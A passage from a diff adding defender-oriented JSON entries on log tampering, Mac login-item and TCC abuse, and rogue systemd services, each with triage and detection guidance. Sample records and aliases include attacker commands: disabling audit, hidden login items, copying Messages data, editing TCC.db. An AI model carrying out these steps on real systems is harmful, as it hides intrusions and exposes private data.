+            "id": "attack-pam-backdoors-and-credential-interception",
+            "title": "PAM backdoors and credential interception"
+          },
+          {
+            "id": "attack-cryptojacking",
+            "title": "Cryptojacking"
+          }
+        ],
+        "artefacts": [
+          {
+            "id": "artefact-process-memory-and-proc-environment-data",
+            "title": "Process memory and /proc environment data"
+          }
+        ]
+      },
+      "related": [
+        "attack-dll-search-order-hijacking-and-side-loading",
+        "attack-kernel-module-rootkit",
+        "attack-pam-backdoors-and-credential-interception",
+        "attack-cryptojacking",
+        "artefact-process-memory-and-proc-environment-data"
+      ],
+      "attack": [
+        {
+          "id": "T1574.006",
+          "name": "Hijack Execution Flow: Dynamic Linker Hijacking",
+          "url": "https://attack.mitre.org/techniques/T1574/006/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Linux manual, how programs find their libraries",
+          "url": "https://man7.org/linux/man-pages/man8/ld.so.8.html"
+        },
+        {
+          "label": "Linux manual, a program's memory map",
+          "url": "https://man7.org/linux/man-pages/man5/proc_pid_maps.5.html"
+        },
+        {
+          "label": "Aqua, perfctl",
+          "url": "https://www.aquasec.com/blog/perfctl-a-stealthy-malware-targeting-millions-of-linux-servers/"
+        },
+        {
+          "label": "Intezer, Symbiote",
+          "url": "https://intezer.com/blog/research/new-linux-threat-symbiote/"
+        },
+        {
+          "label": "Elastic, a rule for the preload file",
+          "url": "https://github.com/elastic/detection-rules/blob/main/rules/linux/privilege_escalation_ld_preload_shared_object_modif.toml"
+        },
+        {
+          "label": "MITRE ATT&CK, Dynamic Linker Hijacking",
+          "url": "https://attack.mitre.org/techniques/T1574/006/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
+    },
+    {
+      "id": "attack-linux-log-tampering",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "linux"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Linux log tampering",
+      "aliases": [
+        "clearing Linux logs",
+        "auth.log deleted",
+        "wtmp",
+        "btmp",
+        "auditctl -e 0",
+        "journal vacuum",
+        "unset HISTFILE"
+      ],
+      "keywords": [
+        "linux log tampering",
+        "endpoint and persistence",
+        "clearing linux logs",
+        "auth.log deleted",
+        "wtmp",
+        "btmp",
+        "auditctl -e 0",
+        "journal vacuum",
+        "unset histfile"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "Linux keeps most of its logs as files in one folder, /var/log. Root may edit or delete any of them. An attacker who has root often does so before they leave, to hide when they came and what they did.",
+      "commonImplementations": [],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1685.006",
+          "T1685.004",
+          "T1070.003"
+        ],
+        "paths": [
+          "ausearch -m CONFIG_CHANGE,DAEMON_END -i",
+          "/var/log/wtmp",
+          "/var/log/auth.log, or /var/log/secure"
+        ],
+        "implementations": []
+      },
+      "shard": "attacks",
+      "significance": "Nothing on the server can be trusted to say what is missing. What gives it away is a gap, or a copy that was sent somewhere else in time.",
+      "triage": [
+        "Take one hour, and compare the server's own log with the copy. A line that is only in the copy was removed.",
+        "Search for audit_enabled=0, and for auditd being stopped when nobody was updating the server.",
+        "Run journalctl --verify, which finds damaged files. It can only prove that nobody changed them if sealing was set up beforehand, and you kept the key elsewhere."
+      ],
+      "caveats": "Every night or week, logrotate puts the old log away and starts an empty one. The journal deletes its oldest files when it is full. Both happen on a timetable, and the older files are still there, with a number or a date in the name.",
+      "stop": [
+        "Send every line to another computer as it is written. The people who run the servers should not be able to delete it there.",
+        "End the audit rules with \"-e 2\". They then cannot be changed until the server restarts, and each attempt is recorded.",
+        "Alert when a server goes quiet, and not only when it says something bad."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker",
+            "what": "knows root's password",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          },
+          {
+            "name": "Linux server",
+            "what": "keeps its own logs",
+            "icon": "<rect x=\"4\" y=\"3\" width=\"16\" height=\"8\" rx=\"1\"/><rect x=\"4\" y=\"13\" width=\"16\" height=\"8\" rx=\"1\"/><path d=\"M8 7h.01M8 17h.01\"/>"
+          },
+          {
+            "name": "Log server",
+            "what": "gets a copy of each line",
+            "icon": "<path d=\"M6 3h9l4 4v14H6z\"/><path d=\"M15 3v4h4M9 12h7M9 16h7\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Sign in",
+            "text": "The server writes a line, as it does for everybody.",
+            "log": {
+              "at": 1,
+              "record": "systemd journal",
+              "fields": [
+                {
+                  "name": "SYSLOG_IDENTIFIER",
+                  "value": "sshd"
+                },
+                {
+                  "name": "MESSAGE",
+                  "value": "Accepted password for root from 203.0.113.45 port 51122 ssh2"
+                }
+              ]
+            }
+          },
+          {
+            "from": 1,
+            "to": 2,
+            "label": "Send a copy, at once",
+            "text": "A second later, that line is on another computer as well.",
+            "quiet": "Sending is not a record of its own. The copy itself is what matters here."
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Turn the audit off",
+            "text": "One command stops the audit system. The last thing it writes is that somebody turned it off.",
+            "log": {
+              "at": 1,
+              "record": "Audit log, CONFIG_CHANGE",
+              "fields": [
+                {
+                  "name": "op",
+                  "value": "set"
+                },
+                {
+                  "name": "audit_enabled",
+                  "value": "0",
+                  "why": "From here on, there are no audit records."
+                },
+                {
+                  "name": "old",
+                  "value": "1"
+                },
+                {
+                  "name": "auid",
+                  "value": "0",
+                  "why": "The account that signed in. Nobody should sign in as root."
+                }
+              ]
+            }
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Cut their lines out",
+            "text": "They remove their address from auth.log, and empty the file that lists sign-ins.",
+            "quiet": "With the audit off, nothing sees this. The file has a gap, and the \"last\" command now says that its list begins today."
+          },
+          {
+            "from": 0,
+            "to": 2,
+            "label": "Too late for this one",
+            "text": "Root on one server has no power over the other.",
+            "log": {
+              "at": 2,
+              "record": "The copy of auth.log",
+              "phrase": "on the log server",
+              "fields": [
+                {
+                  "name": "Dec 28 02:41:07 web01 sshd[8812]",
+                  "value": "Accepted password for root from 203.0.113.45 port 51122 ssh2",
+                  "why": "The server itself no longer has this line."
+                },
+                {
+                  "name": "Dec 28 02:43:55 web01",
+                  "value": "(nothing for 26 minutes)",
+                  "why": "A server that always talks has gone quiet."
+                }
+              ]
+            }
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "Changes to the audit",
+            "value": "ausearch -m CONFIG_CHANGE,DAEMON_END -i",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Read the last ones before a gap."
+          },
+          {
+            "label": "Sign-ins that worked",
+            "value": "/var/log/wtmp",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "Read it with \"last\". The failed ones are in btmp, for \"lastb\"."
+          },
+          {
+            "label": "Text logs",
+            "value": "/var/log/auth.log, or /var/log/secure",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "Debian and Ubuntu, then Red Hat."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-log-clearing-and-defence-impairment",
+            "title": "Log clearing and defence impairment"
+          }
+        ],
+        "artefacts": [
+          {
+            "id": "artefact-shell-history",
+            "title": "Shell history"
+          }
+        ],
+        "learn": [
+          {
+            "id": "ref-linux-journalctl-and-linux-logging",
+            "title": "journalctl and Linux logging"
+          },
+          {
+            "id": "ref-linux-auditd-and-linux-auditing",
+            "title": "auditd and Linux auditing"
+          }
+        ],
+        "services": [
+          {
+            "id": "service-syslog",
+            "title": "Syslog"
+          }
+        ]
+      },
+      "related": [
+        "attack-log-clearing-and-defence-impairment",
+        "artefact-shell-history",
+        "ref-linux-journalctl-and-linux-logging",
+        "ref-linux-auditd-and-linux-auditing",
+        "service-syslog"
+      ],
+      "attack": [
+        {
+          "id": "T1685.006",
+          "name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+          "url": "https://attack.mitre.org/techniques/T1685/006/"
+        },
+        {
+          "id": "T1685.004",
+          "name": "Disable or Modify Tools: Disable or Modify Linux Audit System Log",
+          "url": "https://attack.mitre.org/techniques/T1685/004/"
+        },
+        {
+          "id": "T1070.003",
+          "name": "Indicator Removal: Clear Command History",
+          "url": "https://attack.mitre.org/techniques/T1070/003/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Linux manual, auditctl",
+          "url": "https://man7.org/linux/man-pages/man8/auditctl.8.html"
+        },
+        {
+          "label": "Linux manual, journalctl",
+          "url": "https://man7.org/linux/man-pages/man1/journalctl.1.html"
+        },
+        {
+          "label": "Linux manual, the journal's settings",
+          "url": "https://man7.org/linux/man-pages/man5/journald.conf.5.html"
+        },
+        {
+          "label": "Linux audit, the kinds of record",
+          "url": "https://github.com/linux-audit/audit-documentation/blob/main/specs/messages/message-dictionary.csv"
+        },
+        {
+          "label": "Elastic, a rule for deleted logs",
+          "url": "https://github.com/elastic/detection-rules/blob/main/rules/linux/defense_evasion_log_files_deleted.toml"
+        },
+        {
+          "label": "MITRE ATT&CK, Disable or Modify Linux Audit System Log",
+          "url": "https://attack.mitre.org/techniques/T1685/004/"
+        },
+        {
+          "label": "MITRE ATT&CK, Clear Linux or Mac System Logs",
+          "url": "https://attack.mitre.org/techniques/T1685/006/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
+    },
+    {
       "id": "attack-living-off-the-land-binaries",
       "kind": "attack",
       "section": "attacks",
@@ -15730,6 +17113,252 @@
       ]
     },
     {
+      "id": "attack-mac-login-item-persistence",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "macos"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Mac login item persistence",
+      "aliases": [
+        "Open at Login",
+        "SMAppService",
+        "SMLoginItemSetEnabled",
+        "System Events login item",
+        "BackgroundItems",
+        "sfltool",
+        "background task management"
+      ],
+      "keywords": [
+        "mac login item persistence",
+        "endpoint and persistence",
+        "open at login",
+        "smappservice",
+        "smloginitemsetenabled",
+        "system events login item",
+        "backgrounditems",
+        "sfltool",
+        "background task management"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "Every Mac has a list of apps that open when you sign in. You can add one yourself, and an app can add itself. Malware that has been opened once does the second.",
+      "commonImplementations": [],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1547.015"
+        ],
+        "paths": [
+          "sudo sfltool dumpbtm > items.txt",
+          "osascript -e 'tell application \"System Events\" to get the name of every login item'"
+        ],
+        "implementations": []
+      },
+      "shard": "attacks",
+      "significance": "It needs no administrator and no odd file in a system folder. The item is in plain sight, under a name such as \"Updater\", and most people never look at the page.",
+      "triage": [
+        "Open System Settings, then General, then Login Items & Extensions. Ask the owner about each line under \"Open at Login\".",
+        "For a name you do not know, find the app and see who signed it.",
+        "See when the app's file was made, and what was downloaded that day."
+      ],
+      "caveats": "Password managers, chat, cloud storage and window tools put themselves here, and usually have a switch for it in their own settings. They are in /Applications, and have a known maker.",
+      "stop": [
+        "With device management, choose which items are allowed for work, and tell people about the rest.",
+        "To remove one, take it off the list, quit the app, and then delete it. If it comes back, look for a launch agent that puts it there."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker's app",
+            "what": "was opened once",
+            "icon": "<rect x=\"3\" y=\"4\" width=\"18\" height=\"16\" rx=\"1\"/><path d=\"M3 9h18M6.5 6.5h.01M9.5 6.5h.01\"/>"
+          },
+          {
+            "name": "Mac",
+            "what": "keeps the list of items",
+            "icon": "<rect x=\"4\" y=\"5\" width=\"16\" height=\"11\" rx=\"1\"/><path d=\"M2 19h20\"/>"
+          },
+          {
+            "name": "Mac's owner",
+            "what": "signs in each morning",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Ask to be on the list",
+            "text": "A script tells the Mac to open this app at every sign-in, and to hide its window.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/Users/jo/Applications/Updater.app/Contents/MacOS/Updater"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/usr/bin/osascript"
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "osascript -e tell application \"System Events\" to make login item ... hidden:true",
+                  "why": "\"hidden\" keeps the window out of sight. Honest apps rarely ask for that."
+                }
+              ]
+            },
+            "then": "A newer app asks macOS itself and starts no script. The next record is then the first one you get."
+          },
+          {
+            "from": 1,
+            "to": 1,
+            "label": "Write it down",
+            "text": "The Mac adds the item to its own list.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, BTM_LAUNCH_ITEM_ADD",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "item_url",
+                  "value": "file:///Users/jo/Applications/Updater.app",
+                  "why": "Most apps are in /Applications. This one is in a person's own folder."
+                },
+                {
+                  "name": "app_url",
+                  "value": "file:///Users/jo/Applications/Updater.app"
+                },
+                {
+                  "name": "managed",
+                  "value": "false",
+                  "why": "Your device management did not put it there."
+                },
+                {
+                  "name": "instigator",
+                  "value": "/System/Library/CoreServices/System Events.app",
+                  "why": "The program that did the adding, on behalf of the script."
+                }
+              ]
+            }
+          },
+          {
+            "from": 1,
+            "to": 2,
+            "label": "Open it, day after day",
+            "text": "At each sign-in the app opens again. There is no window, and no icon to notice.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/Users/jo/Applications/Updater.app/Contents/MacOS/Updater",
+                  "why": "The same path, a few seconds after every sign-in."
+                }
+              ]
+            }
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Throw the app away",
+            "text": "The owner drags it to the bin. The entry in the list stays, and points to nothing.",
+            "quiet": "Nothing is recorded, but this helps you. A dead entry shows where the app used to be."
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "The whole list",
+            "value": "sudo sfltool dumpbtm > items.txt",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "Login items, agents and daemons together. Read the name and the path of each."
+          },
+          {
+            "label": "Only what opens at sign-in",
+            "value": "osascript -e 'tell application \"System Events\" to get the name of every login item'",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "Asks for permission the first time."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-launchagent-and-launchdaemon-persistence",
+            "title": "LaunchAgent and LaunchDaemon persistence"
+          },
+          {
+            "id": "attack-shell-startup-file-persistence",
+            "title": "Shell startup file persistence"
+          },
+          {
+            "id": "attack-mac-password-stealers",
+            "title": "Mac password stealers"
+          },
+          {
+            "id": "attack-startup-folder-persistence",
+            "title": "Startup folder persistence"
+          }
+        ]
+      },
+      "related": [
+        "attack-launchagent-and-launchdaemon-persistence",
+        "attack-shell-startup-file-persistence",
+        "attack-mac-password-stealers",
+        "attack-startup-folder-persistence"
+      ],
+      "attack": [
+        {
+          "id": "T1547.015",
+          "name": "Boot or Logon Autostart Execution: Login Items",
+          "url": "https://attack.mitre.org/techniques/T1547/015/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Apple, managing login items",
+          "url": "https://support.apple.com/guide/deployment/manage-login-items-background-tasks-mac-depdca572563/web"
+        },
+        {
+          "label": "Apple, the settings page",
+          "url": "https://support.apple.com/guide/mac-help/change-login-items-extensions-settings-mtusr003/mac"
+        },
+        {
+          "label": "Apple, the background item event",
+          "url": "https://developer.apple.com/documentation/endpointsecurity/es_event_btm_launch_item_add_t"
+        },
+        {
+          "label": "Apple, what one item holds",
+          "url": "https://developer.apple.com/documentation/endpointsecurity/es_btm_launch_item_t"
+        },
+        {
+          "label": "Elastic, a rule for hidden login items",
+          "url": "https://github.com/elastic/detection-rules/blob/main/rules/macos/persistence_creation_hidden_login_item_osascript.toml"
+        },
+        {
+          "label": "MITRE ATT&CK, Login Items",
+          "url": "https://attack.mitre.org/techniques/T1547/015/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
+    },
+    {
       "id": "attack-mac-password-stealers",
       "kind": "attack",
       "section": "attacks",
@@ -16054,7 +17683,293 @@
           "url": "https://attack.mitre.org/techniques/T1204/004/"
         }
       ],
-      "lastReviewed": "2026-12-27"
+      "lastReviewed": "2026-12-28"
+    },
+    {
+      "id": "attack-mac-privacy-permission-abuse",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "macos"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Mac privacy permission abuse (TCC)",
+      "aliases": [
+        "TCC bypass",
+        "Transparency Consent and Control",
+        "TCC.db",
+        "Full Disk Access",
+        "tccd",
+        "tccutil",
+        "screen recording permission",
+        "accessibility permission"
+      ],
+      "keywords": [
+        "mac privacy permission abuse (tcc)",
+        "endpoint and persistence",
+        "tcc bypass",
+        "transparency consent and control",
+        "tcc.db",
+        "full disk access",
+        "tccd",
+        "tccutil",
+        "screen recording permission",
+        "accessibility permission"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "A Mac asks before an app may use the camera, the microphone or your documents. Your answers are kept in a list, and an app that you said yes to is not asked about again. Apple's name for this is TCC.",
+      "commonImplementations": [],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1548.006"
+        ],
+        "paths": [
+          "~/Library/Application Support/com.apple.TCC/TCC.db",
+          "/Library/Application Support/com.apple.TCC/TCC.db",
+          "tccutil reset All com.fastclean.helper"
+        ],
+        "implementations": []
+      },
+      "shard": "attacks",
+      "significance": "An attacker wants to be on that list, or to borrow the place of an app that already is. The strongest entry is Full Disk Access. It opens mail, messages, browser data and backups, all with one switch.",
+      "triage": [
+        "Read three lists in System Settings, under Privacy & Security: Full Disk Access, Accessibility, and screen recording. Ask about each name.",
+        "See whether Terminal, or another program that runs scripts, has Full Disk Access.",
+        "Run \"csrutil status\". If System Integrity Protection is off, the list cannot be trusted."
+      ],
+      "caveats": "Backup and security products need Full Disk Access. Video calls need the camera, the microphone and the screen, and remote support needs Accessibility. Each is asked for soon after the program is installed, and seldom again.",
+      "stop": [
+        "Take Full Disk Access away from Terminal when a job is done.",
+        "Give work apps their permissions through device management, and tell people that they will never be asked to flip these switches.",
+        "Install updates soon. Microsoft keeps finding ways round this, and Apple mends them: powerdir in 2021, HM Surf in 2024 and Sploitlight in 2025."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker's app",
+            "what": "looks like a useful tool",
+            "icon": "<rect x=\"3\" y=\"4\" width=\"18\" height=\"16\" rx=\"1\"/><path d=\"M3 9h18M6.5 6.5h.01M9.5 6.5h.01\"/>"
+          },
+          {
+            "name": "Mac",
+            "what": "keeps the list",
+            "icon": "<rect x=\"4\" y=\"5\" width=\"16\" height=\"11\" rx=\"1\"/><path d=\"M2 19h20\"/>"
+          },
+          {
+            "name": "Mac's owner",
+            "what": "says yes or no",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 2,
+            "label": "\"Turn this on to continue\"",
+            "text": "The app shows a friendly picture of the settings page, with an arrow to the switch.",
+            "quiet": "A picture inside an app is not recorded. macOS never turns Full Disk Access on by itself, so the owner has to be persuaded."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Turn on Full Disk Access",
+            "text": "The owner flips the switch and types their password. The list has a new name on it.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, TCC_MODIFY",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "service",
+                  "value": "SystemPolicyAllFiles",
+                  "why": "Apple's name for Full Disk Access."
+                },
+                {
+                  "name": "identity",
+                  "value": "com.fastclean.helper",
+                  "why": "Who got it. Look up the maker."
+                },
+                {
+                  "name": "right",
+                  "value": "Allowed"
+                },
+                {
+                  "name": "reason",
+                  "value": "User Set (via Preferences)",
+                  "why": "A person did this, by hand, in System Settings."
+                }
+              ]
+            },
+            "then": "This record is new in macOS 15.4. Older Macs keep the answer and make no event."
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Read whatever it likes",
+            "text": "Mail, messages and the browser's files are open to it now.",
+            "quiet": "Reading a file is not written down. A security product that watches files may see it."
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Or borrow somebody else's yes",
+            "text": "A script that runs in Terminal gets what Terminal was given. If Terminal has Full Disk Access, so does everything typed or pasted there.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/bin/zsh"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/bin/cp"
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "cp /Users/jo/Library/Messages/chat.db /tmp/.m",
+                  "why": "The message history, copied to a hidden file. Nobody was asked."
+                }
+              ]
+            }
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Or edit the list",
+            "text": "A program with Full Disk Access can change one person's list. The list for the whole Mac is safe while a protection called SIP is on, unless there is a hole.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/bin/bash"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/usr/bin/sqlite3"
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "sqlite3 /Users/jo/Library/Application Support/com.apple.TCC/TCC.db ...",
+                  "why": "No ordinary program opens this file with a database tool."
+                }
+              ]
+            }
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "One person's list",
+            "value": "~/Library/Application Support/com.apple.TCC/TCC.db",
+            "platform": "macOS",
+            "kind": "path",
+            "note": "Work on a copy. Reading it needs Full Disk Access."
+          },
+          {
+            "label": "The list for the whole Mac",
+            "value": "/Library/Application Support/com.apple.TCC/TCC.db",
+            "platform": "macOS",
+            "kind": "path",
+            "note": "Who has Full Disk Access is written here."
+          },
+          {
+            "label": "Take an app off every list",
+            "value": "tccutil reset All com.fastclean.helper",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "It then has to ask again."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-mac-password-stealers",
+            "title": "Mac password stealers"
+          },
+          {
+            "id": "attack-fake-mac-installers",
+            "title": "Fake Mac installers"
+          }
+        ],
+        "artefacts": [
+          {
+            "id": "artefact-browser-cookies-and-session-stores",
+            "title": "Browser cookies and session stores"
+          },
+          {
+            "id": "artefact-macos-keychain",
+            "title": "macOS Keychain"
+          }
+        ]
+      },
+      "related": [
+        "attack-mac-password-stealers",
+        "attack-fake-mac-installers",
+        "artefact-browser-cookies-and-session-stores",
+        "artefact-macos-keychain"
+      ],
+      "attack": [
+        {
+          "id": "T1548.006",
+          "name": "Abuse Elevation Control Mechanism: TCC Manipulation",
+          "url": "https://attack.mitre.org/techniques/T1548/006/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Apple, how access to files is controlled",
+          "url": "https://support.apple.com/guide/security/controlling-app-access-to-files-secddd1d86a6/web"
+        },
+        {
+          "label": "Apple, the privacy settings",
+          "url": "https://support.apple.com/guide/mac-help/change-privacy-security-settings-on-mac-mchl211c911f/mac"
+        },
+        {
+          "label": "Objective-See, the new record and what it holds",
+          "url": "https://objective-see.org/blog/blog_0x7F.html"
+        },
+        {
+          "label": "Microsoft, powerdir",
+          "url": "https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/"
+        },
+        {
+          "label": "Microsoft, HM Surf",
+          "url": "https://www.microsoft.com/en-us/security/blog/2024/10/17/new-macos-vulnerability-hm-surf-could-lead-to-unauthorized-data-access/"
+        },
+        {
+          "label": "Microsoft, Sploitlight",
+          "url": "https://www.microsoft.com/en-us/security/blog/2025/07/28/sploitlight-analyzing-a-spotlight-based-macos-tcc-vulnerability/"
+        },
+        {
+          "label": "Elastic, a rule for changes to the list",
+          "url": "https://github.com/elastic/detection-rules/blob/main/rules/macos/defense_evasion_privacy_controls_tcc_database_modification.toml"
+        },
+        {
+          "label": "The tccutil command",
+          "url": "https://keith.github.io/xcode-man-pages/tccutil.1.html"
+        },
+        {
+          "label": "MITRE ATT&CK, TCC Manipulation",
+          "url": "https://attack.mitre.org/techniques/T1548/006/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
     },
     {
       "id": "attack-malicious-documents-and-macros",
@@ -22477,6 +24392,315 @@
       }
     },
     {
+      "id": "attack-rogue-systemd-service",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "linux"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Rogue systemd services",
+      "aliases": [
+        "systemd persistence",
+        "malicious systemd unit",
+        ".service file",
+        "systemctl enable",
+        "drop-in",
+        "override.conf",
+        "linger"
+      ],
+      "keywords": [
+        "rogue systemd services",
+        "endpoint and persistence",
+        "systemd persistence",
+        "malicious systemd unit",
+        ".service file",
+        "systemctl enable",
+        "drop-in",
+        "override.conf",
+        "linger",
+        "gogetter",
+        "teamtnt"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "On most Linux servers, systemd starts everything: the web server, the database, the clock. Each one has a short text file that says what to run. The attacker writes one more.",
+      "commonImplementations": [
+        "GOGETTER",
+        "TeamTNT"
+      ],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1543.002",
+          "T1569.003"
+        ],
+        "paths": [
+          "systemctl list-unit-files --state=enabled",
+          "systemctl cat nginx",
+          "~/.config/systemd/user/"
+        ],
+        "implementations": [
+          "GOGETTER",
+          "TeamTNT"
+        ]
+      },
+      "shard": "attacks",
+      "significance": "Their program then starts with the server and is started again if it is killed. The file looks like a hundred others beside it. Sandworm kept its way into a Ukrainian power company like this in 2022.",
+      "triage": [
+        "Sort the files in /etc/systemd/system by date, and read what is newest.",
+        "Look at each ExecStart line. Be wary of /tmp, /var/tmp, hidden folders, and a shell with a long command after it.",
+        "Look in people's own folders too. A service there needs no root, and \"linger\" keeps it going when nobody is signed in."
+      ],
+      "caveats": "Packages put their files in /usr/lib/systemd/system. Administrators and setup tools such as Ansible use /etc/systemd/system, usually for the same few names on every server. A file on one server only, with no package and no ticket, is the one to read.",
+      "stop": [
+        "Keep a list of the services that each kind of server should have, and compare it every day.",
+        "To remove one, copy the file and the program first. Then disable it, delete both and run systemctl daemon-reload."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker",
+            "what": "already has root",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          },
+          {
+            "name": "systemd",
+            "what": "starts every service",
+            "icon": "<circle cx=\"12\" cy=\"12\" r=\"2.6\"/><circle cx=\"12\" cy=\"12\" r=\"6.4\"/><path d=\"M12 2.6v3M12 18.4v3M2.6 12h3M18.4 12h3M5.4 5.4l2.1 2.1M16.5 16.5l2.1 2.1M18.6 5.4l-2.1 2.1M7.5 16.5l-2.1 2.1\"/>"
+          },
+          {
+            "name": "Attacker's server",
+            "what": "waits for a call",
+            "icon": "<path d=\"M7 18a5 5 0 0 1-.6-9.96A6 6 0 0 1 18 9a4.5 4.5 0 0 1-.5 9z\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Write a service file",
+            "text": "It gets a dull name and a dull description. Two lines matter: which program to run, and \"start it again if it stops\".",
+            "log": {
+              "at": 1,
+              "record": "Audit log, a watched file",
+              "phrase": "on the server",
+              "fields": [
+                {
+                  "name": "name",
+                  "value": "/etc/systemd/system/dbus-refresh.service"
+                },
+                {
+                  "name": "nametype",
+                  "value": "CREATE"
+                },
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/bash",
+                  "why": "Software arrives through dpkg or rpm. This was typed."
+                },
+                {
+                  "name": "auid",
+                  "value": "1001"
+                },
+                {
+                  "name": "key",
+                  "value": "systemd"
+                }
+              ]
+            },
+            "then": "Ask for it with the rule \"-a always,exit -F arch=b64 -F dir=/etc/systemd/system -F perm=wa -F key=systemd\"."
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Turn it on",
+            "text": "\"Enable\" means start it every time, and \"now\" means straight away too.",
+            "log": {
+              "at": 1,
+              "record": "Audit log, SERVICE_START",
+              "phrase": "on the server",
+              "fields": [
+                {
+                  "name": "unit",
+                  "value": "dbus-refresh",
+                  "why": "A name that you have not seen before."
+                },
+                {
+                  "name": "exe",
+                  "value": "/usr/lib/systemd/systemd"
+                },
+                {
+                  "name": "res",
+                  "value": "success"
+                }
+              ]
+            },
+            "then": "Auditing writes this one by itself, with no rule. The journal says \"Started\" and the description, which the attacker chose."
+          },
+          {
+            "from": 1,
+            "to": 2,
+            "label": "Run it, and keep running it",
+            "text": "It calls out and waits for orders. Kill it, and it is back in seconds.",
+            "log": {
+              "at": 1,
+              "record": "systemd journal",
+              "phrase": "on the server",
+              "fields": [
+                {
+                  "name": "_SYSTEMD_UNIT",
+                  "value": "dbus-refresh.service"
+                },
+                {
+                  "name": "_EXE",
